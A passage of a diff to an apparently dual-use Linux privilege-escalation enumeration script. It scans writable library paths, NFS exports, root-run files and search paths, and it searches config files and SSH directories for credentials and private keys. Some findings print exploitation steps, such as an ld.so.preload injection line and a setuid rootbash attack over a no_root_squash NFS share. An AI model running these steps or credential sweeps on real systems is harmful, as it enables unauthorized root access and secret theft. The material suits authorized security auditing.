         "echo /tmp/pe.so > /etc/ld.so.preload"
 fi
 
-if [ -r /etc/ld.so.conf ]; then
+# Loader configuration: /etc/ld.so.conf usually only says "include
+# /etc/ld.so.conf.d/*.conf", so follow the includes to the real directories.
+LDCONF_FILES="/etc/ld.so.conf"
+for _pass in 1 2; do
+    for lcf in $LDCONF_FILES; do
+        [ -r "$lcf" ] || continue
+        while read -r kw pat _; do
+            [ "$kw" = include ] && [ -n "$pat" ] || continue
+            case "$pat" in /*) ;; *) pat="/etc/$pat" ;; esac
+            incdir=$(dirname "$pat")
+            if [ "$_pass" -eq 1 ] && [ "$incdir" != /etc/ld.so.conf.d ] && incw=$(why_writable "$incdir"); then
+                add_finding HIGH "Loader configuration is included from a directory you can write: $incdir" \
+                    "$lcf: include $pat
+$incdir: $incw
+A .conf file placed here adds directories to the library search path at the next ldconfig run." \
+                    "cat $lcf
+ls -ld $incdir"
+            fi
+            for g in $pat; do
+                [ -f "$g" ] || continue
+                case " $LDCONF_FILES " in *" $g "*) ;; *) LDCONF_FILES="$LDCONF_FILES $g" ;; esac
+            done
+        done < "$lcf"
+    done
+done
+for lcf in $LDCONF_FILES; do
+    [ -r "$lcf" ] || continue
     while IFS= read -r libdir; do
-        case "$libdir" in ''|'#'*|include*) continue ;; esac
-        [ -d "$libdir" ] && [ -w "$libdir" ] || continue
-        add_finding HIGH "Writable library path: $libdir" "Listed in /etc/ld.so.conf" \
-            "# Drop a malicious .so here, then: ldconfig"
-    done < /etc/ld.so.conf
-fi
+        libdir=${libdir%%#*}; libdir=$(printf '%s' "$libdir" | tr -d '[:space:]')
+        case "$libdir" in ''|include*|hwcap*) continue ;; esac
+        case "$libdir" in /*) ;; *) continue ;; esac
+        ldw=$(why_writable "$libdir") || continue
+        ldsev=HIGH
+        ldlibs=$(ls "$libdir" 2>/dev/null | grep -E '\.so' | head -5 | tr '\n' ' ')
+        [ -n "$ldlibs" ] && ldsev=CRIT
+        add_finding "$ldsev" "Library directory in the loader search path that you can write: $libdir" \
+            "listed in $lcf
+$libdir: $ldw
+libraries currently there: ${ldlibs:-(none)}
+Every dynamically linked program, setuid ones included, loads libraries from the trusted
+loader path. A library that is already here can be replaced directly; a new one is picked
+up after the next ldconfig run." \
+            "cat $lcf
+ls -la $libdir
+ldconfig -p | grep -F '$libdir'"
+    done < "$lcf"
+done
 
 ETC_W=""
 for etcfile in /etc/sudoers /etc/crontab /etc/ssh/sshd_config /etc/ld.so.conf \
@@ -2776,10 +3092,11 @@ done
 fi
 
 # =============================== NFS ===============================
-if [ -r /etc/exports ] && grep -v '^\s*#' /etc/exports 2>/dev/null | grep -q "no_root_squash"; then
-    SHARE=$(grep "no_root_squash" /etc/exports | grep -v '^\s*#' | awk '{print $1}' | head -1)
+EXPORTS=$(cat /etc/exports /etc/exports.d/*.exports 2>/dev/null | grep -vE '^[[:space:]]*(#|$)')
+if printf '%s\n' "$EXPORTS" | grep -q "no_root_squash"; then
+    SHARE=$(printf '%s\n' "$EXPORTS" | grep "no_root_squash" | awk '{print $1}' | head -1)
     add_finding CRIT "NFS export with no_root_squash: $SHARE" \
-        "$(grep 'no_root_squash' /etc/exports | grep -v '^\s*#')" \
+        "$(printf '%s\n' "$EXPORTS" | grep 'no_root_squash')" \
         "# ---- on YOUR attacking box, as root ----
 mkdir -p /mnt/nfs
 mount -o rw,vers=3 $(hostname -I 2>/dev/null | awk '{print $1}'):$SHARE /mnt/nfs
@@ -2788,6 +3105,13 @@ chmod +s /mnt/nfs/rootbash
 # ---- back on the target ----
 $SHARE/rootbash -p"
 fi
+EXP_ANON0=$(printf '%s\n' "$EXPORTS" | grep -E 'anon(uid|gid)=0([,)]|$)')
+[ -n "$EXP_ANON0" ] && add_finding CRIT "NFS export maps clients to uid 0 (anonuid=0)" \
+    "$(printf '%s\n' "$EXP_ANON0" | cap_list 6)
+Squashed users are mapped to the anonymous uid. With anonuid=0 that is root, so with all_squash
+every client user writes to the export as root; no_root_squash is not needed for the same effect." \
+    "cat /etc/exports /etc/exports.d/*.exports 2>/dev/null
+showmount -e 127.0.0.1 2>/dev/null"
 
 # ================== CUSTOM CRON JOBS / USER CRONTAB ================
 # Everything in this block only reads. It lists what runs, who owns it and
@@ -2920,8 +3244,8 @@ if [ "$IS_ROOT" -eq 0 ]; then
     if [ -n "$ROOT_IN_MINE" ]; then
         add_finding MED "Root-owned files inside directories you own" \
             "$(printf '%s\n' "$ROOT_IN_MINE" | cap_list 10)
-Something running as root writes here. Find out what, and how often
-(compare timestamps, or re-run with --watch)." \
+You own the directory, so these can be renamed or replaced whoever made them. If a root
+process comes back for them (compare timestamps, or re-run with --watch) that is a way in." \
             "ls -la --time-style=full-iso $(dirname "$(printf '%s\n' "$ROOT_IN_MINE" | head -1 | awk '{print $NF}')")"
     fi
 
@@ -3089,10 +3413,12 @@ if [ "$IS_ROOT" -eq 0 ]; then
 fi
 
 # ========================= CREDENTIALS =============================
-CRED_RE='(password|passwd|pwd|secret|token|api[_-]?key|db_pass(word)?)[[:space:]]*[=:][[:space:]]*[^[:space:]#]'
+# keyword = value, keyword: value, and the quoted forms PHP and arrays use:
+# define('DB_PASSWORD', 'x')  /  'password' => 'x'
+CRED_RE="(password|passwd|pwd|secret|token|api[_-]?key|db_pass(word)?)[\"']?[[:space:]]*([=:][[:space:]]*[^[:space:]#]|(,|=>)[[:space:]]*[\"'][^\"'])|requirepass[[:space:]]+[^[:space:]]|--password[= ][^[:space:]]"
 # NOPASSWD: is sudoers syntax, not a credential — without it every
 # "NOPASSWD:ALL" line matches CRED_RE via the "passwd" substring.
-NOISE_RE='^[[:space:]]*(#|//|\*|;|--)|example|changeme|placeholder|your_|xxxx|\$\{|<%=|REPLACE|NOPASSWD|PASSWD[[:space:]]*:[[:space:]]*(ALL|NONE)'
+NOISE_RE='^([0-9]+:)?[[:space:]]*(#|//|\*|;|--)|example|changeme|placeholder|your_|xxxx|\$\{|<%=|REPLACE|NOPASSWD|PASSWD[[:space:]]*:[[:space:]]*(ALL|NONE)'
 
 for cf in "$HOME/.bash_history" "$HOME/.zsh_history" "$HOME/.mysql_history" \
     "$HOME/.psql_history" "$HOME/.my.cnf" "/etc/shadow.bak" "/etc/passwd.bak" \
@@ -3116,13 +3442,15 @@ PS_CREDS=$(ps -eo user=,args= 2>/dev/null \
 
 # Decide by content, not by name: a name match on *key* reports
 # authorized_keys as a private key and misses keys with unusual names.
-for keydir in /home/*/.ssh /root/.ssh; do
+KEYS_SEEN=" "
+for keydir in $( { awk -F: '$6 != "" && $6 != "/" {print $6 "/.ssh"}' /etc/passwd 2>/dev/null; ls -d /home/*/.ssh /root/.ssh 2>/dev/null; } | sort -u); do
     [ -d "$keydir" ] || continue
     for keyfile in "$keydir"/*; do
         [ -f "$keyfile" ] && [ -r "$keyfile" ] || continue
         head -c 300 "$keyfile" 2>/dev/null | grep -q 'PRIVATE KEY' || continue
-        kuser=$(echo "$keyfile" | awk -F/ '{print $3}')
-        [ "$kuser" = ".ssh" ] && kuser=root
+        KEYS_SEEN="${KEYS_SEEN}$keyfile "
+        kuser=$(awk -F: -v h="${keydir%/.ssh}" '$6==h {print $1; exit}' /etc/passwd 2>/dev/null)
+        [ -n "$kuser" ] || kuser=$(echo "$keyfile" | awk -F/ '{print $3}')
         kowner=$(stat -c '%U' "$keyfile" 2>/dev/null)
         if [ "$kowner" = "$ME" ] && [ "$IS_ROOT" -eq 0 ]; then
             # Your own key is not an escalation, but it may open other hosts.
@@ -3138,18 +3466,69 @@ ssh -i /tmp/k $kuser@127.0.0.1"
     done
 done
 
-# config files with real credential values
+# In source code a keyword followed by "=" is usually a parameter, not a
+# secret, so there only a quoted literal or a password on a command line counts.
+CODE_CRED_RE="(password|passwd|pwd|secret|token|api[_-]?key|db_pass(word)?)[A-Za-z0-9_]*[\"']?[[:space:]]*([=:]|,|=>)[[:space:]]*[\"'][^\"'\$<{ ]{4,}[\"']|^[[:space:]]*(export[[:space:]]+)?[A-Za-z0-9_]*(PASS|PASSWORD|PASSWD|SECRET|TOKEN|APIKEY|API_KEY)[A-Za-z0-9_]*=[^\$[:space:]\"'(][^[:space:]]{3,}|--password[= ][^\$[:space:]]|[[:space:]]-p[\"']?[^[:space:]\$-][^[:space:]]{3,}.*(mysql|dump|sshpass)|(mysql|mysqldump|sshpass)[^|]*[[:space:]]-p[\"']?[^[:space:]\$-][^[:space:]]{3,}"
+# config files with real credential values. Newest first, so that the
+# caps cut off stale vendor files rather than the application's own config.
+CRED_FILES=$(
+    {
+        timeout 25 find /var/www /opt /srv /home /etc /usr/local /var/backups /mnt /root -maxdepth 6 -type f -readable -size -600k \( \
+            -name '.env' -o -name '.env.*' -o -name '*.env' -o -name 'wp-config.php*' -o -name 'configuration.php*' \
+            -o -name 'config*.php*' -o -name 'settings.php' -o -name 'LocalSettings.php' -o -name 'db.php' \
+            -o -name 'database.*' -o -name 'settings.py' -o -name 'local_settings.py' -o -name 'appsettings*.json' \
+            -o -name 'application*.properties' -o -name 'application*.yml' -o -name '.my.cnf' -o -name '*.cnf' \
+            -o -name '.pgpass' -o -name '.netrc' -o -name '.git-credentials' -o -name 'credentials' \
+            -o -name 'credentials.*' -o -name 'secrets.*' -o -name '.htpasswd' -o -name 'tomcat-users.xml' \
+            -o -name 'docker-compose*.yml' -o -name '.npmrc' -o -name '.pypirc' -o -name '*.cfg' -o -name '*.ini' \) \
+            ! -path '*/node_modules/*' ! -path '/etc/ssl/*' ! -path '/etc/alternatives/*' ! -path '*/.git/objects/*' \
+            ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '/usr/local/lib/scan/*' \
+            ! -path '*/third_party/*' ! -path '*/vendor/*' ! -path '*/testdata/*' ! -path '*/tests/*' \
+            ! -name '*.py' ! -name '*.js' ! -name '*.ts' ! -name '*.go' ! -name '*.rb' ! -name '*.java' \
+            ! -name '*.c' ! -name '*.h' ! -name '*.md' ! -name '*.html' ! -name '*.rst' \
+            -printf '%T@ %p\n' 2>/dev/null
+        # application and maintenance code outside the system directories
+        timeout 20 find /var/www /opt /srv /usr/local/bin /usr/local/sbin /usr/local/etc /etc/default /etc/cron.d /etc/cron.daily \
+            -maxdepth 5 -type f -readable -size -200k \( -name '*.conf' -o -name '*.yml' -o -name '*.yaml' -o -name '*.json' \
+            -o -name '*.xml' -o -name '*.sh' -o -name '*.py' -o -name '*.pl' -o -name '*.php' -o -name '*.rb' \
+            -o -name '*.properties' -o -name '*.txt' -o ! -name '*.*' \) \
+            ! -path '*/node_modules/*' ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '*/.git/*' \
+            ! -path '*/vendor/*' ! -path '/usr/local/lib/scan/*' -newer /etc/hostname \
+            -printf '%T@ %p\n' 2>/dev/null
+        # files that root units load as environment
+        # shellcheck disable=SC2046
+        for ef in $(grep -rhsiE '^[[:space:]]*EnvironmentFile[[:space:]]*=' /etc/systemd/system /usr/lib/systemd/system 2>/dev/null \
+            | cut -d= -f2- | sed 's/^[[:space:]]*-*//' | sort -u); do
+            [ -f "$ef" ] && [ -r "$ef" ] && printf '9999999999 %s\n' "$ef"
+        done
+    } | sort -rn | cut -d' ' -f2- | awk '!seen[$0]++' | head -400)
+
+CRED_N=0
+CRED_MORE=""
 while IFS= read -r envfile; do
     [ -n "$envfile" ] || continue
-    HITS=$(grep -inE "$CRED_RE" "$envfile" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4)
+    grep -Iq . "$envfile" 2>/dev/null || continue
+    case "$envfile" in
+        *.py|*.sh|*.pl|*.rb|*.js|*.php|*.bash|*.txt|*.xml|*.json|*.yml|*.yaml) cre="$CODE_CRED_RE" ;;
+        *.*) cre="$CRED_RE" ;;
+        *) cre="$CODE_CRED_RE" ;;
+    esac
+    case "$envfile" in *wp-config.php*|*config*.php*|*settings.php|*.env|*.env.*) cre="$CRED_RE" ;; esac
+    HITS=$(grep -inE "$cre" "$envfile" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4 | cut -c1-180)
     [ -n "$HITS" ] || continue
-    add_finding HIGH "Credentials in $envfile" "$(echo "$HITS" | sed 's/^/  /')" \
+    if [ "$CRED_N" -ge 12 ]; then
+        CRED_MORE="${CRED_MORE}${envfile}
+"
+        continue
+    fi
+    CRED_N=$((CRED_N + 1))
+    add_finding HIGH "Credentials in $envfile" "$(echo "$HITS" | sed 's/^/  /')
+$(ls -l "$envfile" 2>/dev/null | awk '{print $1, $3":"$4}')
+$(reuse_hint)" \
         "cat $envfile"
-done < <(find /var/www /opt /srv /home /etc -maxdepth 4 \( \
-    -name '.env' -o -name 'wp-config.php' -o -name 'configuration.php' \
-    -o -name 'config.php' -o -name 'db.php' -o -name 'database.yml' \
-    -o -name 'settings.py' -o -name 'appsettings.json' -o -name 'application.properties' \
-    -o -name '*.cfg' -o -name '*.ini' \) -readable -type f 2>/dev/null | head -60)
+done <<< "$CRED_FILES"
+[ -n "$CRED_MORE" ] && add_finding MED "More files that look like they hold credentials" \
+    "$(printf '%s' "$CRED_MORE" | cap_list 15)" "grep -inE 'passw|secret|token|key' $(printf '%s' "$CRED_MORE" | head -1)"
 
 # cloud.cfg ships a NOPASSWD sudo template for its default user. That is only
 # a real finding if the user it names actually exists on this box.
@@ -3172,6 +3551,879 @@ if [ -r /var/lib/cloud/instance/user-data.txt ] && [ -s /var/lib/cloud/instance/
         "cat /var/lib/cloud/instance/user-data.txt"
 fi
 
+# =================== WHAT ROOT RUNS, AND WHAT IT TOUCHES ===========
+# A root job is only as safe as every file it runs, sources or works on.
+# Collect what root executes (level 1), then read the scripts among those
+# for the files and directories they use in turn (level 2 and 3), and test
+# each path for write access, including replace-by-rename. Read-only.
+UNIT_DIRS="/etc/systemd/system /run/systemd/system /usr/lib/systemd/system /usr/local/lib/systemd/system"
+[ -L /lib ] || UNIT_DIRS="$UNIT_DIRS /lib/systemd/system"
+
+unit_is_root() {
+    local u
+    u=$(grep -ihE '^[[:space:]]*User[[:space:]]*=' "$1" 2>/dev/null | tail -1 | cut -d= -f2- | tr -d '[:space:]')
+    [ -z "$u" ] || [ "$u" = root ] || [ "$u" = 0 ]
+}
+
+# Emits "PATH<TAB>KIND<TAB>SOURCE"; KIND x = executed, c = decide by looks
+l1_targets() {
+    local nonroot f d line
+    # systemd units that run as root: Exec* commands and EnvironmentFile
+    # shellcheck disable=SC2086
+    nonroot=$(grep -rlsiE '^[[:space:]]*User[[:space:]]*=' $UNIT_DIRS 2>/dev/null | while IFS= read -r f; do
+        unit_is_root "$f" || printf '%s:\n' "$f"; done)
+    # shellcheck disable=SC2086
+    grep -rHsiE '^[[:space:]]*(Exec[A-Za-z]+|EnvironmentFile)[[:space:]]*=' $UNIT_DIRS 2>/dev/null \
+        | { if [ -n "$nonroot" ]; then grep -vF -- "$nonroot"; else cat; fi; } \
+        | awk '{
+            i = index($0, ":"); f = substr($0, 1, i - 1); rest = substr($0, i + 1)
+            j = index(rest, "="); key = rest; sub(/=.*/, "", key); gsub(/[ \t]/, "", key)
+            v = substr(rest, j + 1); gsub(/["\047;=]/, " ", v); n = split(v, a, /[ \t]+/); first = 1
+            for (k = 1; k <= n; k++) {
+                t = a[k]; sub(/^[-+!@:|]+/, "", t)
+                if (t == "") continue
+                if (t ~ /^\//) print t "\t" (first || key ~ /^Environment/ ? "x" : "c") "\tsystemd unit " f " (" key ")"
+                first = 0
+            }
+        }'
+
+    # crontabs: every path on every job line
+    for f in /etc/crontab /etc/anacrontab /etc/cron.d/* /var/spool/cron/crontabs/* /var/spool/cron/root; do
+        [ -f "$f" ] && [ -r "$f" ] || continue
+        grep -vE "$CRON_LINE_RE" "$f" 2>/dev/null | awk "$ABS_AWK" \
+            | awk -F'\t' -v f="$f" '{print $1 "\tc\tcron job in " f ": " $2}'
+    done
+
+    # files root runs or reads directly because of where they are
+    for d in /etc/cron.hourly /etc/cron.daily /etc/cron.weekly /etc/cron.monthly /etc/init.d \
+        /etc/update-motd.d /etc/profile.d /etc/NetworkManager/dispatcher.d /etc/network/if-up.d \
+        /etc/network/if-pre-up.d /etc/network/if-down.d /etc/ppp/ip-up.d /etc/apt/apt.conf.d \
+        /etc/logrotate.d /etc/pam.d /etc/udev/rules.d /etc/ld.so.conf.d /etc/polkit-1/rules.d \
+        /etc/dbus-1/system.d /etc/ssh/sshd_config.d /etc/sudoers.d /etc/doas.d /etc/modprobe.d \
+        /etc/sysctl.d /etc/security/limits.d /etc/xinetd.d /etc/exports.d; do
+        [ -d "$d" ] || continue
+        for f in "$d"/*; do
+            [ -f "$f" ] && printf '%s\tx\troot reads or runs every file in %s\n' "$f" "$d"
+        done
+    done
+    for f in /etc/rc.local /etc/profile /etc/bash.bashrc /etc/zsh/zshenv /etc/zsh/zshrc /etc/environment \
+        /etc/ssh/sshd_config /etc/logrotate.conf /etc/ld.so.conf /etc/ld.so.preload /etc/doas.conf \
+        /etc/inittab /etc/exports /etc/fstab /etc/login.defs /etc/security/pam_env.conf /etc/aliases \
+        /root/.bashrc /root/.profile /root/.bash_profile /root/.ssh/authorized_keys; do
+        { [ -e "$f" ] || [ "$f" = /root/.ssh/authorized_keys ]; } && printf '%s\tx\tread or run by root (%s)\n' "$f" "$f"
+    done
+
+    # commands named inside configuration that root acts on
+    {
+        # logrotate script blocks
+        cat /etc/logrotate.conf /etc/logrotate.d/* 2>/dev/null \
+            | awk '/^[ \t]*(pre|post)rotate|^[ \t]*(first|last)action|^[ \t]*preremove/ {s=1; next} /endscript/ {s=0} s' \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tlogrotate script block: " $2}'
+        # apt hooks
+        grep -hsE 'Invoke|Pre-Install-Pkgs|Post-Install' /etc/apt/apt.conf /etc/apt/apt.conf.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tapt hook: " $2}'
+        # udev RUN programs
+        grep -hsE 'RUN(\+|)=|PROGRAM=' /etc/udev/rules.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tudev rule: " $2}'
+        # D-Bus system-activated services
+        grep -hsE '^[[:space:]]*Exec[[:space:]]*=' /usr/share/dbus-1/system-services/* /etc/dbus-1/system-services/* \
+            /usr/local/share/dbus-1/system-services/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tD-Bus system service: " $2}'
+        # sshd helper programs
+        grep -hsiE '^[[:space:]]*(AuthorizedKeysCommand|AuthorizedPrincipalsCommand|ForceCommand|Subsystem)[[:space:]]' \
+            /etc/ssh/sshd_config /etc/ssh/sshd_config.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tsshd_config: " $2}'
+        # PAM helper programs and lists
+        grep -hsE 'pam_exec\.so|pam_listfile\.so|pam_script' /etc/pam.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tPAM: " $2}'
+        # inittab / xinetd servers
+        grep -hsE 'server[[:space:]]*=' /etc/xinetd.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\txinetd service: " $2}'
+        # at jobs, when readable
+        cat /var/spool/cron/atjobs/* /var/spool/at/* 2>/dev/null | grep -vE '^[A-Za-z_]+=|^(umask|cd|export)' \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tat job: " $2}'
+    } 2>/dev/null
+
+    # what root is running right now
+    ps -eo user=,args= 2>/dev/null | awk '$1=="root" || $1=="0" { $1=""; print }' \
+        | grep -vE '^ *\[|gtfo-check|ps -eo' | cut -c1-300 | sort -u \
+        | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\trunning root process:" $2}'
+
+    # commands sudo lets you run
+    if [ -n "$SUDO_OUTPUT" ]; then
+        printf '%s\n' "$SUDO_OUTPUT" | grep -E '^[[:space:]]+\(' | awk "$ABS_AWK" \
+            | awk -F'\t' '{gsub(/^[ \t]+/, "", $2); print $1 "\tc\tsudo rule: " $2}'
+    fi
+}
+
+RX_CRIT=""; RX_HIGH=""; RX_MED=""
+RX_SEEN=" "
+SCANNED=" "
+SCAN_N=0
+
+rx_row() {   # BUCKET PATH REASON SOURCE
+    case "$RX_SEEN" in *" $2 "*) return ;; esac
+    RX_SEEN="${RX_SEEN}$2 "
+    local row="$2
+    why:  $3
+    used: $(printf '%s' "$4" | cut -c1-220)
+"
+    case "$1" in
+        CRIT) RX_CRIT="${RX_CRIT}${row}" ;;
+        HIGH) RX_HIGH="${RX_HIGH}${row}" ;;
+        *)    RX_MED="${RX_MED}${row}" ;;
+    esac
+}
+
+# Does LINE run or source PATH (as opposed to reading or writing it)?
+line_runs() {
+    local l="$1" p="$2"
+    l="${l#"${l%%[![:space:]]*}"}"
+    case "$l" in
+        "$p"*|*". $p"*|*"source $p"*|*"sh $p"*|*"bash $p"*|*"exec $p"*|*"python $p"*|*"python3 $p"*\
+        |*"perl $p"*|*"ruby $p"*|*"php $p"*|*"run-parts"*"$p"*|*"&& $p"*|*"; $p"*|*"| $p"*|*"\"$p\""*) return 0 ;;
+    esac
+    return 1
+}
+
+# scan_script FILE SOURCE DEPTH — follow what a root-run script uses
+scan_script() {
+    local s="$1" src="$2" depth="$3" p line r sz
+    [ "$SCAN_N" -lt 80 ] || return
+    case "$SCANNED" in *" $s "*) return ;; esac
+    [ -f "$s" ] && [ -r "$s" ] || return
+    case "$s" in /usr/bin/*|/usr/sbin/*|/bin/*|/sbin/*|/usr/lib/*|/lib/*|/usr/share/*|/usr/libexec/*) return ;; esac
+    sz=$(stat -c %s "$s" 2>/dev/null) || return
+    [ "$sz" -lt 262144 ] 2>/dev/null || return
+    grep -Iq . "$s" 2>/dev/null || return
+    SCANNED="${SCANNED}$s "; SCAN_N=$((SCAN_N + 1))
+    while IFS=$'\t' read -r p line; do
+        [ -n "$p" ] || continue
+        case "$p" in
+            /dev/*|/proc/*|/sys/*|/usr/bin/*|/usr/sbin/*|/bin/*|/sbin/*|/usr/lib/*|/lib/*|/lib64/*|/usr/share/*|/usr/include/*) continue ;;
+            /dev|/proc|/sys|/tmp|/var/tmp|/dev/shm|/etc|/var|/usr|/home|/root|/opt|/srv|/run|/var/log|/var/run|/var/lib) continue ;;
+        esac
+        [ "$p" = "$s" ] && continue
+        line=$(printf '%s' "$line" | sed 's/^[[:space:]]*//' | cut -c1-160)
+        case "$p" in
+            /tmp/*|/var/tmp/*|/dev/shm/*)
+                # A fixed name in a world-writable directory: whoever creates it first owns it.
+                case "$p$line" in *XXXX*|*mktemp*|*tempfile*|*'$$'*) continue ;; esac
+                if [ ! -e "$p" ] || [ -w "$p" ] || [ -O "$p" ]; then
+                    if line_runs "$line" "$p"; then
+                        rx_row CRIT "$p" "fixed path in a world-writable directory, and root runs it" "$s ($src): $line"
+                    else
+                        rx_row MED "$p" "fixed path in a world-writable directory (symlink / pre-creation)" "$s ($src): $line"
+                    fi
+                fi
+                continue ;;
+        esac
+        if r=$(why_writable "$p"); then
+            if [ -d "$p" ]; then
+                case "$line" in
+                    *'*'*|*run-parts*|*' -R '*|*' -r '*|*--recursive*|*rsync*|*'tar '*|*chown*|*chmod*|*' for '*|'for '*)
+                        r="$r; this line works on everything in it (wildcard, loop or recursive operation)" ;;
+                esac
+                rx_row HIGH "$p/" "$r" "$s ($src): $line"
+            elif line_runs "$line" "$p" || is_execish "$p"; then
+                rx_row CRIT "$p" "$r" "$s ($src): $line"
+            else
+                rx_row HIGH "$p" "$r" "$s ($src): $line"
+            fi
+        elif [ "$depth" -lt 3 ] && [ -f "$p" ]; then
+            scan_script "$p" "used by $s" $((depth + 1))
+        fi
+    done < <(awk "$ABS_AWK" "$s" 2>/dev/null | head -150)
+}
+
+if [ "$IS_ROOT" -eq 0 ]; then
+    L1=$(l1_targets 2>/dev/null | awk -F'\t' '!seen[$1]++')
+    ALREADY=$(printf '%s\n%s\n%s\n' "$CRON_W" "$SVC_W" "$(printf '%s\n' "$CRON_DIRW" | awk '{print $1}')")
+    while IFS=$'\t' read -r p kind src; do
+        [ -n "$p" ] || continue
+        case "$p" in /dev/*|/proc/*|/sys/*|/dev|/proc|/sys|/|/tmp|/var/tmp) continue ;; esac
+        if r=$(why_writable "$p"); then
+            printf '%s\n' "$ALREADY" | grep -qxF -- "$p" && continue
+            if [ -d "$p" ]; then
+                case "$src" in
+                    *'*'*|*' -R '*|*rsync*|*'tar '*|*chown*|*chmod*)
+                        r="$r; the job works on everything in it (wildcard or recursive operation)" ;;
+                esac
+                rx_row HIGH "$p/" "$r" "$src"
+            elif [ "$kind" = x ] || is_execish "$p"; then
+                rx_row CRIT "$p" "$r" "$src"
+            else
+                rx_row HIGH "$p" "$r" "$src"
+            fi
+        elif [ -f "$p" ]; then
+            scan_script "$p" "$src" 1
+        fi
+    done <<< "$L1"
+
+    if [ -n "$RX_CRIT" ]; then
+        add_finding CRIT "Files that root runs or loads, and that you can change" \
+            "$(printf '%s' "$RX_CRIT" | head -72)" \
+            "$(printf '%s' "$RX_CRIT" | grep -v '^    ' | head -4 | sed 's/^/ls -ld /')"
+    fi
+    if [ -n "$RX_HIGH" ]; then
+        add_finding HIGH "Files and directories a root job works on, and that you can change" \
+            "$(printf '%s' "$RX_HIGH" | head -72)
+Read the job: a file it copies, chowns, archives or parses from here is input you control." \
+            "$(printf '%s' "$RX_HIGH" | grep -v '^    ' | head -4 | sed 's/^/ls -ld /')"
+    fi
+    if [ -n "$RX_MED" ]; then
+        add_finding MED "Root jobs that use fixed paths in /tmp" \
+            "$(printf '%s' "$RX_MED" | head -45)" ""
+    fi
+
+    # Drop-in directories of root units: a new *.conf there overrides the unit.
+    UNIT_DROPINS=""
+    # shellcheck disable=SC2086
+    while IFS= read -r d; do
+        [ -n "$d" ] || continue
+        r=$(why_writable "$d") && UNIT_DROPINS="${UNIT_DROPINS}$d  ($r)
+"
+    done < <(find $UNIT_DIRS -maxdepth 1 -type d \( -name '*.d' -o -name '*.wants' -o -name '*.requires' \) 2>/dev/null)
+    [ -n "$UNIT_DROPINS" ] && add_finding CRIT "Writable systemd drop-in directory" \
+        "$(printf '%s' "$UNIT_DROPINS" | cap_list 8)
+A .conf file placed here overrides settings of the unit it belongs to." \
+        "systemctl cat $(basename "$(printf '%s' "$UNIT_DROPINS" | head -1 | awk '{print $1}')" .d) 2>/dev/null"
+
+    # Directories whose contents root reads as configuration or runs.
+    CFG_DIRS_W=""
+    for d in /etc/apt/apt.conf.d /etc/logrotate.d /etc/pam.d /etc/polkit-1/rules.d /etc/polkit-1/localauthority \
+        /etc/dbus-1/system.d /etc/dbus-1/system-services /usr/share/dbus-1/system-services /etc/udev/rules.d \
+        /etc/ssh /etc/ssh/sshd_config.d /etc/update-motd.d /etc/NetworkManager/dispatcher.d /etc/network/if-up.d \
+        /etc/default /etc/security /etc/cron.weekly /etc/cron.monthly /etc/exports.d /etc/modprobe.d \
+        /etc/sysctl.d /etc/environment.d /etc/xinetd.d /etc/doas.d /etc/bash_completion.d /etc/rc.d \
+        /usr/local/bin /usr/local/sbin /usr/local/lib /usr/lib/systemd/system /usr/share/polkit-1/rules.d \
+        /usr/share/polkit-1/actions /etc/systemd /etc/systemd/user /etc/skel /root /root/.ssh; do
+        [ -d "$d" ] || continue
+        r=$(why_writable "$d") && CFG_DIRS_W="${CFG_DIRS_W}$d  ($r)
+"
+    done
+    [ -n "$CFG_DIRS_W" ] && add_finding HIGH "Writable directories that root reads configuration or programs from" \
+        "$(printf '%s' "$CFG_DIRS_W" | cap_list 12)
+Root picks up whatever is placed here: config drop-ins, hooks, or programs found through its PATH." \
+        "ls -ld $(printf '%s' "$CFG_DIRS_W" | head -3 | awk '{printf "%s ", $1}')"
+fi
+
+# ============ SEARCH PATHS ROOT INHERITS (PATH, PYTHONPATH, ...) ====
+# A directory you control in a search path used by root is a place to
+# answer a lookup first. Directories that do not exist yet count too.
+if [ "$IS_ROOT" -eq 0 ]; then
+    ENVP_BAD=""
+    ENVP_SEV=HIGH
+    while IFS=$'\t' read -r label var val; do
+        [ -n "$val" ] || continue
+        val=$(printf '%s' "$val" | tr -d '"'"'")
+        IFS=':' read -ra EPD <<< "$val"
+        for d in "${EPD[@]}"; do
+            case "$d" in *'$'*|*'%'*) continue ;; esac
+            case "$d" in
+                ""|.|./*|[!/]*)
+                    [ "$var" = PATH ] || [ "$var" = LD_LIBRARY_PATH ] || continue
+                    ENVP_BAD="${ENVP_BAD}$var in $label has a relative entry '${d:-<empty>}' (resolved from the job's working directory)
+" ; continue ;;
+            esac
+            if r=$(why_writable "$d"); then
+                ENVP_BAD="${ENVP_BAD}$var in $label: $d  ($r)
+"
+                case "$label" in *cron*|*systemd*|*sudo*|*"at job"*) ENVP_SEV=CRIT ;; esac
+            fi
+        done
+    done < <(
+        {
+            grep -HsE '^[[:space:]]*(export[[:space:]]+)?(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD|GEM_PATH|CLASSPATH)[[:space:]]*=' \
+                /etc/environment /etc/default/* /etc/sysconfig/* /etc/crontab /etc/cron.d/* /etc/profile /etc/profile.d/* \
+                /etc/bash.bashrc /etc/security/pam_env.conf /var/spool/cron/atjobs/* /var/spool/at/* 2>/dev/null \
+                | sed -E 's/^([^:]*):[[:space:]]*(export[[:space:]]+)?([A-Z0-9_]+)[[:space:]]*=[[:space:]]*/\1\t\3\t/' \
+                | sed -E 's#^/etc/(crontab|cron\.d/[^\t]*)\t#cron (/etc/\1)\t#; s#^/var/spool/[^\t]*\t#at job\t#'
+            # shellcheck disable=SC2086
